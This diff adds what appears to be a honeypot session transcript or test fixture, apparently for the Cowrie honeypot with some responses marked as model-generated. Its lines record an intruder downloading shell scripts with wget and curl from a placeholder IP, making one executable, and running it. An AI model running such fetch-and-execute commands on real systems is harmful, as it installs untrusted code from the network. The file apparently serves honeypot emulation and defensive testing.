@@ -1,0 +1,12 @@
+$ wget http://203.0.113.50/x.sh
+<<cowrie:wget http://203.0.113.50/x.sh>>
+$ curl -O http://203.0.113.50/y.sh
+<<cowrie:curl -O http://203.0.113.50/y.sh>>
+$ ls -l
+<<model>>
+-rw-r--r-- 1 root root 0 Jun  1 12:00 x.sh
+-rw-r--r-- 1 root root 0 Jun  1 12:00 y.sh
+$ chmod +x x.sh
+
+$ ./x.sh
+<<model>>
